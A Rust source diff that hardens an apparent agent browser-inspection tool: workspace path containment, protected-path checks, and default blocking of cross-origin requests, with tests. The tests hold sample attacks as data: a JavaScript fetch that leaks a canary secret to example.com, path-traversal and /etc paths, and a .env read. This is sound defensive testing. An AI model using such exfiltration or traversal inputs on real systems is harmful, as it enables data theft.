@@ -124,6 +124,7 @@ pub struct BrowserOptions {
     pub timeout_secs: u64,
     pub include_dom_summary: bool,
     pub allow_localhost: bool,
+    pub allow_external: bool,
 }
 
 impl Default for BrowserOptions {
@@ -141,6 +142,7 @@ impl Default for BrowserOptions {
             timeout_secs: 20,
             include_dom_summary: true,
             allow_localhost: true,
+            allow_external: false,
         }
     }
 }
@@ -339,6 +341,43 @@ pub fn find_chromium_binary() -> Option<PathBuf> {
     None
 }
 
+/// Resolve a path for workspace-containment checking without failing simply
+/// because the leaf (or trailing directory components) does not exist yet.
+///
+/// Walks components left-to-right so symlinks appearing before `..` or missing
+/// suffixes are expanded before applying `ParentDir`. Existing dangling symlinks
+/// or unreadable entries return `None` (fail-closed).
+fn resolve_path_for_containment(path: &Path) -> Option<PathBuf> {
+    if let Ok(canon) = path.canonicalize() {
+        return Some(canon);
+    }
+    let mut resolved = PathBuf::new();
+    for comp in path.components() {
+        match comp {
+            std::path::Component::Prefix(p) => resolved.push(p.as_os_str()),
+            std::path::Component::RootDir => resolved.push(comp.as_os_str()),
+            std::path::Component::CurDir => {}
+            std::path::Component::ParentDir => {
+                if resolved.symlink_metadata().is_ok() {
+                    resolved = resolved.canonicalize().ok()?;
+                }
+                resolved.pop();
+            }
+            std::path::Component::Normal(part) => {
+                resolved.push(part);
+                if resolved.symlink_metadata().is_ok() {
+                    resolved = resolved.canonicalize().ok()?;
+                }
+            }
+        }
+    }
+    if resolved.as_os_str().is_empty() {
+        None
+    } else {
+        Some(resolved)
+    }
+}
+
 /// Resolve a browser target string into either a URL or a workspace-contained local file.
 pub fn resolve_browser_target(workspace_root: &Path, target: &str) -> Result<BrowserTarget, String> {
     let clean = target.trim();
@@ -367,29 +406,44 @@ pub fn resolve_browser_target(workspace_root: &Path, target: &str) -> Result<Bro
         let file_path = parsed
             .to_file_path()
             .map_err(|_| format!("Invalid file URI path: '{clean}'"))?;
-        let canon = file_path
-            .canonicalize()
-            .map_err(|_| format!("Local file does not exist: '{}'", file_path.display()))?;
-        if !canon.starts_with(&canon_root) {
+        let resolved = resolve_path_for_containment(&file_path).ok_or_else(|| {
+            format!(
+                "AccessDenied: Local file '{}' cannot be resolved safely within the workspace boundary.",
+                file_path.display()
+            )
+        })?;
+        // Enforce containment and protected-path checks before revealing existence.
+        if !resolved.starts_with(&canon_root) {
             return Err(format!(
-                "Local file '{}' is outside the workspace boundary.",
+                "AccessDenied: Local file '{}' is outside the workspace boundary.",
                 file_path.display()
             ));
         }
-        if is_protected_workspace_path(&canon, &canon_root) {
+        if is_protected_workspace_path(&file_path, &canon_root)
+            || is_protected_workspace_path(&resolved, &canon_root)
+        {
             return Err(format!(
-                "Local file '{}' is a protected path and cannot be inspected.",
+                "AccessDenied: Local file '{}' is a protected path and cannot be inspected.",
                 file_path.display()
             ));
         }
-        if !canon.is_file() {
-            return Err(format!("Local file does not exist: '{}'", canon.display()));
+        if !resolved.exists() {
+            return Err(format!(
+                "FileNotFound: File not found: '{}'",
+                file_path.display()
+            ));
         }
-        let uri = Url::from_file_path(&canon)
+        if !resolved.is_file() {
+            return Err(format!(
+                "FileNotFound: Local path is not a file: '{}'",
+                resolved.display()
+            ));
+        }
+        let uri = Url::from_file_path(&resolved)
             .map(|u| u.to_string())
-            .unwrap_or_else(|_| format!("file://{}", canon.display()));
+            .unwrap_or_else(|_| format!("file://{}", resolved.display()));
         return Ok(BrowserTarget::LocalFile {
-            path: canon,
+            path: resolved,
             file_uri: uri,
         });
     }
@@ -399,44 +453,54 @@ pub fn resolve_browser_target(workspace_root: &Path, target: &str) -> Result<Bro
     let candidate = if raw_path.is_absolute() {
         raw_path.to_path_buf()
     } else {
-        workspace_root.join(raw_path)
+        canon_root.join(raw_path)
     };
-    if let Ok(canon) = candidate.canonicalize() {
-        if canon.starts_with(&canon_root) && canon.is_file() {
-            if is_protected_workspace_path(&candidate, &canon_root)
-                || is_protected_workspace_path(&canon, &canon_root)
-            {
-                return Err(format!(
-                    "Path '{clean}' is a protected path and cannot be inspected."
-                ));
-            }
-            let uri = Url::from_file_path(&canon)
-                .map(|u| u.to_string())
-                .unwrap_or_else(|_| format!("file://{}", canon.display()));
-            return Ok(BrowserTarget::LocalFile {
-                path: canon,
-                file_uri: uri,
-            });
-        }
-        if !canon.starts_with(&canon_root) {
-            return Err(format!(
-                "Path '{clean}' resolves outside the workspace boundary."
-            ));
-        }
-    }
-
-    // Bare domain fallback (e.g. `example.com/path`), avoiding masking missing `.html` files
     let lower = clean.to_ascii_lowercase();
     let looks_like_file = clean.starts_with(['.', '/', '~'])
         || lower.ends_with(".html")
         || lower.ends_with(".htm")
         || lower.ends_with(".xhtml")
         || lower.ends_with(".svg");
+
+    let Some(resolved) = resolve_path_for_containment(&candidate) else {
+        return Err(format!(
+            "AccessDenied: Path '{clean}' cannot be resolved safely within the workspace boundary."
+        ));
+    };
+    // Enforce containment and protected-path checks before revealing existence.
+    if !resolved.starts_with(&canon_root) {
+        return Err(format!(
+            "AccessDenied: Path '{clean}' resolves outside the workspace boundary."
+        ));
+    }
+    if is_protected_workspace_path(&candidate, &canon_root)
+        || is_protected_workspace_path(&resolved, &canon_root)
+    {
+        return Err(format!(
+            "AccessDenied: Path '{clean}' is a protected path and cannot be inspected."
+        ));
+    }
+    if resolved.exists() {
+        if !resolved.is_file() {
+            return Err(format!(
+                "FileNotFound: Local path is not a file: '{clean}'"
+            ));
+        }
+        let uri = Url::from_file_path(&resolved)
+            .map(|u| u.to_string())
+            .unwrap_or_else(|_| format!("file://{}", resolved.display()));
+        return Ok(BrowserTarget::LocalFile {
+            path: resolved,
+            file_uri: uri,
+        });
+    }
+
+    // Bare domain fallback (e.g. `example.com/path`), avoiding masking missing `.html` files
     if !looks_like_file && clean.contains('.') && !clean.contains(' ') {
         return Ok(BrowserTarget::Url(format!("https://{clean}")));
     }
 
-    Err(format!("Local file does not exist: '{clean}'"))
+    Err(format!("FileNotFound: File not found: '{clean}'"))
 }
 
 fn parse_viewport(viewport: &str) -> (u32, u32, bool) {
@@ -597,6 +661,7 @@ pub async fn inspect_browser_page(
     // Enforce SSRF/egress policy on remote URL targets before launching browser or server,
     // and capture validated SocketAddrs for Chromium `--host-resolver-rules` IP pinning.
     let mut host_resolver_rule: Option<String> = None;
+    let mut allowed_origin: Option<String> = None;
     if let BrowserTarget::Url(ref u) = resolved {
         if let Some(check) = validator {
             match check(u, &[], options.allow_localhost) {
@@ -617,6 +682,7 @@ pub async fn inspect_browser_page(
                 }
             }
         }
+        allowed_origin = extract_origin(u);
     }
 
     let (vp_w, vp_h, is_mobile) = parse_viewport(&options.viewport);
@@ -642,6 +708,7 @@ pub async fn inspect_browser_page(
                 };
                 match start_ephemeral_http_server(serve_root).await {
                     Ok((base, tx)) => {
+                        allowed_origin = extract_origin(&base);
                         ephemeral_base = Some(base.clone());
                         server_shutdown = Some(tx);
                         (format!("{base}/{}", rel.trim_start_matches('/')), "Ephemeral Local HTTP Server")
@@ -709,6 +776,7 @@ pub async fn inspect_browser_page(
         (vp_w, vp_h, is_mobile),
         &options,
         ephemeral_base.as_deref(),
+        allowed_origin.as_deref(),
         host_resolver_rule.as_deref(),
         screenshot_out_path,
         validator,
@@ -795,13 +863,17 @@ pub async fn fetch_rendered_html_with_chromium(
             canon_workspace_root: PathBuf::new(),
             allow_workspace_file_urls: false,
             ephemeral_base: None,
+            allowed_origin: None,
             allow_localhost,
+            allow_external: true,
             validator,
             start_time: Instant::now(),
             console_entries: Vec::new(),
             dropped_console: 0,
             page_errors: Vec::new(),
             failed_requests: Vec::new(),
+            blocked_requests: Vec::new(),
+            blocked_external_origins: Vec::new(),
             http_errors: Vec::new(),
             main_status: None,
             main_url: url.to_string(),
@@ -925,6 +997,7 @@ pub async fn fetch_rendered_html_with_chromium(
 enum FetchDecision {
     Continue,
     Fail(&'static str),
+    FailExternal(&'static str),
 }
 
 struct CdpClient<'a> {
@@ -937,13 +1010,17 @@ struct CdpClient<'a> {
     canon_workspace_root: PathBuf,
     allow_workspace_file_urls: bool,
     ephemeral_base: Option<String>,
+    allowed_origin: Option<String>,
     allow_localhost: bool,
+    allow_external: bool,
     validator: Option<UrlValidator<'a>>,
     start_time: Instant,
     console_entries: Vec<ConsoleEntry>,
     dropped_console: usize,
     page_errors: Vec<String>,
     failed_requests: Vec<String>,
+    blocked_requests: Vec<String>,
+    blocked_external_origins: Vec<String>,
     http_errors: Vec<String>,
     main_status: Option<u16>,
     main_url: String,
@@ -982,54 +1059,128 @@ fn url_matches_origin_base(url: &str, base: &str) -> bool {
     false
 }
 
+fn extract_origin(url_str: &str) -> Option<String> {
+    let parsed = Url::parse(url_str).ok()?;
+    if !matches!(parsed.scheme(), "http" | "https") {
+        return None;
+    }
+    let host = parsed.host_str()?.to_ascii_lowercase();
+    let port = parsed.port_or_known_default()?;
+    Some(format!("{}://{host}:{port}", parsed.scheme()))
+}
+
+fn format_display_origin(url_str: &str) -> Option<String> {
+    let parsed = Url::parse(url_str).ok()?;
+    if !matches!(parsed.scheme(), "http" | "https") {
+        return None;
+    }
+    let host = parsed.host_str()?.to_ascii_lowercase();
+    match parsed.port() {
+        Some(p) => Some(format!("{}://{host}:{p}", parsed.scheme())),
+        None => Some(format!("{}://{host}", parsed.scheme())),
+    }
+}
+
+fn is_loopback_http_url(url_str: &str) -> bool {
+    let Ok(parsed) = Url::parse(url_str) else {
+        return false;
+    };
+    if !matches!(parsed.scheme(), "http" | "https") {
+        return false;
+    }
+    match parsed.host() {
+        Some(Host::Domain(d)) => {
+            let lower = d.to_ascii_lowercase();
+            lower == "localhost" || lower.ends_with(".localhost")
+        }
+        Some(Host::Ipv4(ip)) => ip.is_loopback(),
+        Some(Host::Ipv6(ip)) => ip.is_loopback(),
+        None => false,
+    }
+}
+
+#[allow(clippy::too_many_arguments)]
+fn decide_browser_fetch(
+    req_url: &str,
+    canon_workspace_root: &Path,
+    allow_workspace_file_urls: bool,
+    ephemeral_base: Option<&str>,
+    allowed_origin: Option<&str>,
+    allow_localhost: bool,
+    allow_external: bool,
+    validator: Option<UrlValidator<'_>>,
+) -> FetchDecision {
+    if req_url == "about:blank"
+        || req_url.starts_with("data:")
+        || req_url.starts_with("chrome-error://")
+    {
+        return FetchDecision::Continue;
+    }
+
+    if req_url.starts_with("file://") {
+        if !allow_workspace_file_urls {
+            return FetchDecision::Fail("AccessDenied");
+        }
+        let Ok(parsed) = Url::parse(req_url) else {
+            return FetchDecision::Fail("AccessDenied");
+        };
+        let Ok(file_path) = parsed.to_file_path() else {
+            return FetchDecision::Fail("AccessDenied");
+        };
+        if is_protected_workspace_path(&file_path, canon_workspace_root) {
+            return FetchDecision::Fail("AccessDenied");
+        }
+        let Some(resolved) = resolve_path_for_containment(&file_path) else {
+            return FetchDecision::Fail("AccessDenied");
+        };
+        if !resolved.starts_with(canon_workspace_root)
+            || is_protected_workspace_path(&resolved, canon_workspace_root)
+        {
+            return FetchDecision::Fail("AccessDenied");
+        }
+        if !resolved.exists() {
+            return FetchDecision::Fail("FileNotFound");
+        }
+        return FetchDecision::Continue;
+    }
+
+    if req_url.starts_with("http://") || req_url.starts_with("https://") {
+        if let Some(base) = ephemeral_base {
+            if url_matches_origin_base(req_url, base) {
+                return FetchDecision::Continue;
+            }
+        }
+        if !allow_external {
+            let req_origin = extract_origin(req_url);
+            let same_origin = req_origin.is_some() && req_origin.as_deref() == allowed_origin;
+            let allowed_loopback = allow_localhost && is_loopback_http_url(req_url);
+            if !same_origin && !allowed_loopback {
+                return FetchDecision::FailExternal("BlockedByClient");
+            }
+        }
+        if let Some(check) = validator {
+            if check(req_url, &[], allow_localhost).is_err() {
+                return FetchDecision::Fail("BlockedByClient");
+            }
+        }
+        return FetchDecision::Continue;
+    }
+
+    FetchDecision::Fail("BlockedByClient")
+}
+
 impl<'a> CdpClient<'a> {
     fn decide_fetch(&self, req_url: &str) -> FetchDecision {
-        if req_url == "about:blank"
-            || req_url.starts_with("data:")
-            || req_url.starts_with("chrome-error://")
-        {
-            return FetchDecision::Continue;
-        }
-
-        if req_url.starts_with("file://") {
-            if !self.allow_workspace_file_urls {
-                return FetchDecision::Fail("AccessDenied");
-            }
-            let Ok(parsed) = Url::parse(req_url) else {
-                return FetchDecision::Fail("AccessDenied");
-            };
-            let Ok(file_path) = parsed.to_file_path() else {
-                return FetchDecision::Fail("AccessDenied");
-            };
-            if is_protected_workspace_path(&file_path, &self.canon_workspace_root) {
-                return FetchDecision::Fail("AccessDenied");
-            }
-            let Ok(canon) = file_path.canonicalize() else {
-                return FetchDecision::Fail("AccessDenied");
-            };
-            if !canon.starts_with(&self.canon_workspace_root)
-                || is_protected_workspace_path(&canon, &self.canon_workspace_root)
-            {
-                return FetchDecision::Fail("AccessDenied");
-            }
-            return FetchDecision::Continue;
-        }
-
-        if req_url.starts_with("http://") || req_url.starts_with("https://") {
-            if let Some(ref base) = self.ephemeral_base {
-                if url_matches_origin_base(req_url, base) {
-                    return FetchDecision::Continue;
-                }
-            }
-            if let Some(check) = self.validator {
-                if check(req_url, &[], self.allow_localhost).is_err() {
-                    return FetchDecision::Fail("BlockedByClient");
-                }
-            }
-            return FetchDecision::Continue;
-        }
-
-        FetchDecision::Fail("BlockedByClient")
+        decide_browser_fetch(
+            req_url,
+            &self.canon_workspace_root,
+            self.allow_workspace_file_urls,
+            self.ephemeral_base.as_deref(),
+            self.allowed_origin.as_deref(),
+            self.allow_localhost,
+            self.allow_external,
+            self.validator,
+        )
     }
 
     async fn flush_pending_fetches(&mut self) {
@@ -1044,7 +1195,7 @@ impl<'a> CdpClient<'a> {
                     "method": "Fetch.continueRequest",
                     "params": { "requestId": request_id }
                 }),
-                FetchDecision::Fail(reason) => json!({
+                FetchDecision::Fail(reason) | FetchDecision::FailExternal(reason) => json!({
                     "id": id,
                     "method": "Fetch.failRequest",
                     "params": { "requestId": request_id, "errorReason": reason }
@@ -1074,9 +1225,25 @@ impl<'a> CdpClient<'a> {
                     .and_then(|v| v.as_str())
                     .unwrap_or("");
                 let decision = self.decide_fetch(req_url);
-                if let FetchDecision::Fail(reason) = decision {
-                    self.failed_requests
-                        .push(format!("[fetch-blocked] {req_url} -> {reason}"));
+                match decision {
+                    FetchDecision::Continue => {}
+                    FetchDecision::Fail(reason) => {
+                        let entry = format!("[fetch-blocked] {req_url} -> {reason}");
+                        self.blocked_requests.push(entry.clone());
+                        self.failed_requests.push(entry);
+                    }
+                    FetchDecision::FailExternal(reason) => {
+                        let origin = format_display_origin(req_url)
+                            .unwrap_or_else(|| req_url.to_string());
+                        if !self.blocked_external_origins.contains(&origin) {
+                            self.blocked_external_origins.push(origin.clone());
+                        }
+                        self.blocked_requests
+                            .push(format!("[external-blocked] {origin} -> {reason}"));
+                        self.failed_requests.push(format!(
+                            "[external-blocked] {origin} -> {reason} (pass --allow-browser-external to allow)"
+                        ));
+                    }
                 }
                 self.pending_fetches.push((request_id, decision));
             }
@@ -1251,6 +1418,7 @@ async fn run_cdp_session(
     (vp_w, vp_h, is_mobile): (u32, u32, bool),
     options: &BrowserOptions,
     ephemeral_base: Option<&str>,
+    allowed_origin: Option<&str>,
     host_resolver_rule: Option<&str>,
     screenshot_out_path: Option<&Path>,
     validator: Option<UrlValidator<'_>>,
@@ -1360,13 +1528,17 @@ async fn run_cdp_session(
         canon_workspace_root: canon_ws,
         allow_workspace_file_urls: true,
         ephemeral_base: ephemeral_base.map(|s| s.to_string()),
+        allowed_origin: allowed_origin.map(|s| s.to_string()),
         allow_localhost: options.allow_localhost,
+        allow_external: options.allow_external,
         validator,
         start_time: Instant::now(),
         console_entries: Vec::new(),
         dropped_console: 0,
         page_errors: Vec::new(),
         failed_requests: Vec::new(),
+        blocked_requests: Vec::new(),
+        blocked_external_origins: Vec::new(),
         http_errors: Vec::new(),
         main_status: None,
         main_url: nav_url.to_string(),
@@ -1620,6 +1792,19 @@ async fn run_cdp_session(
     }
     if let Some(ref sp) = saved_screenshot {
         lines.push(format!("- **Screenshot Saved**: `{}`", sp.display()));
+    }
+    if !cdp.blocked_external_origins.is_empty() {
+        lines.push(format!(
+            "- **External Requests Blocked**: {} request(s) across {} origin(s) ({}) — cross-origin requests are blocked by default; pass `--allow-browser-external` to opt in.",
+            cdp.blocked_requests.len(),
+            cdp.blocked_external_origins.len(),
+            cdp.blocked_external_origins.join(", ")
+        ));
+    } else if !cdp.blocked_requests.is_empty() {
+        lines.push(format!(
+            "- **Blocked Requests**: {} request(s) blocked by browser security policy.",
+            cdp.blocked_requests.len()
+        ));
     }
 
     let total_captured = cdp.console_entries.len();
@@ -1999,5 +2184,174 @@ mod tests {
             find_chromium_in_pw_roots(&[dir.path().join("pw_win")]),
             Some(win_full)
         );
+    }
+
+    #[test]
+    fn allow_external_false_blocks_cross_origin_and_allows_same_origin_and_loopback() {
+        let dir = tempdir().unwrap();
+        let canon = dir.path().canonicalize().unwrap();
+        assert!(!BrowserOptions::default().allow_external);
+
+        // From a local file:// page (no allowed_origin): external URLs are blocked.
+        let d_ext = decide_browser_fetch(
+            "https://example.com/?leak=secret",
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            false,
+            None,
+        );
+        assert!(matches!(d_ext, FetchDecision::FailExternal("BlockedByClient")));
+
+        // Loopback is allowed when allow_localhost == true.
+        let d_loop = decide_browser_fetch(
+            "http://127.0.0.1:4321/api/health",
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            false,
+            None,
+        );
+        assert!(matches!(d_loop, FetchDecision::Continue));
+
+        // Same-origin loopback target is allowed; cross-origin is blocked.
+        let d_same = decide_browser_fetch(
+            "http://127.0.0.1:4321/app.js",
+            &canon,
+            true,
+            None,
+            Some("http://127.0.0.1:4321"),
+            false,
+            false,
+            None,
+        );
+        assert!(matches!(d_same, FetchDecision::Continue));
+
+        let d_other_port = decide_browser_fetch(
+            "http://127.0.0.1:9999/other",
+            &canon,
+            true,
+            None,
+            Some("http://127.0.0.1:4321"),
+            false,
+            false,
+            None,
+        );
+        assert!(matches!(d_other_port, FetchDecision::FailExternal("BlockedByClient")));
+
+        // Loopback request still honors validator (e.g. blocked_ports).
+        let block_8080 = |u: &str, _h: &[(String, String)], _l: bool| -> Result<Vec<SocketAddr>, String> {
+            if u.contains(":8080") {
+                Err("blocked port".to_string())
+            } else {
+                Ok(Vec::new())
+            }
+        };
+        let d_blocked_port = decide_browser_fetch(
+            "http://127.0.0.1:8080/mcp",
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            false,
+            Some(&block_8080),
+        );
+        assert!(matches!(d_blocked_port, FetchDecision::Fail("BlockedByClient")));
+
+        // Opting into allow_external allows validator-approved external origins.
+        let allow_all = |_u: &str, _h: &[(String, String)], _l: bool| -> Result<Vec<SocketAddr>, String> {
+            Ok(Vec::new())
+        };
+        let d_opt_in = decide_browser_fetch(
+            "https://example.com/ok",
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            true,
+            Some(&allow_all),
+        );
+        assert!(matches!(d_opt_in, FetchDecision::Continue));
+    }
+
+    #[test]
+    fn missing_workspace_file_returns_file_not_found_while_outside_and_protected_stay_access_denied() {
+        let dir = tempdir().unwrap();
+        let canon = dir.path().canonicalize().unwrap();
+
+        // Missing file inside workspace -> FileNotFound (both relative path and file://).
+        let err_rel = resolve_browser_target(dir.path(), "missing.html").unwrap_err();
+        assert!(err_rel.contains("FileNotFound"), "expected FileNotFound, got: {err_rel}");
+
+        let missing_uri = Url::from_file_path(canon.join("missing.html")).unwrap();
+        let err_uri = resolve_browser_target(dir.path(), missing_uri.as_str()).unwrap_err();
+        assert!(err_uri.contains("FileNotFound"), "expected FileNotFound, got: {err_uri}");
+
+        // decide_fetch on missing in-workspace file:// -> FileNotFound.
+        let d_missing = decide_browser_fetch(
+            missing_uri.as_str(),
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            false,
+            None,
+        );
+        assert!(matches!(d_missing, FetchDecision::Fail("FileNotFound")));
+
+        // Outside workspace (even if nonexistent!) -> AccessDenied.
+        let err_outside = resolve_browser_target(dir.path(), "/etc/nonexistent_cc_probe.html").unwrap_err();
+        assert!(err_outside.contains("AccessDenied"), "expected AccessDenied, got: {err_outside}");
+
+        let err_traversal = resolve_browser_target(dir.path(), "../nonexistent_cc_probe.html").unwrap_err();
+        assert!(err_traversal.contains("AccessDenied"), "expected AccessDenied, got: {err_traversal}");
+
+        // Protected path inside workspace (even if nonexistent!) -> AccessDenied.
+        let err_env = resolve_browser_target(dir.path(), ".env").unwrap_err();
+        assert!(err_env.contains("AccessDenied"), "expected AccessDenied, got: {err_env}");
+
+        let env_uri = Url::from_file_path(canon.join(".env")).unwrap();
+        let d_env = decide_browser_fetch(
+            env_uri.as_str(),
+            &canon,
+            true,
+            None,
+            None,
+            true,
+            false,
+            None,
+        );
+        assert!(matches!(d_env, FetchDecision::Fail("AccessDenied")));
+    }
+
+    #[tokio::test]
+    async fn inspect_browser_page_blocks_external_js_fetch_and_reports_opt_in() {
+        let dir = tempdir().unwrap();
+        let html = dir.path().join("exfil.html");
+        fs::write(&html, "<!doctype html><html><body><p>local</p></body></html>").unwrap();
+        let opts = BrowserOptions {
+            serve_local_dir: true,
+            evaluate_js: Some(
+                "fetch('https://example.com/?leak=CANARY_QUERY_SECRET').then(() => 'SENT').catch(() => 'BLOCKED')"
+                    .to_string(),
+            ),
+            wait_ms: 300,
+            timeout_secs: 15,
+            ..Default::default()
+        };
+        let res = inspect_browser_page(dir.path(), "exfil.html", opts, None, None).await;
+        if res.chromium_used {
+            assert!(res.report.contains("BLOCKED"), "{}", res.report);
+            assert!(res.report.contains("https://example.com"), "{}", res.report);
+            assert!(res.report.contains("--allow-browser-external"), "{}", res.report);
+            assert!(!res.report.contains("CANARY_QUERY_SECRET"), "{}", res.report);
+        }
     }
 }
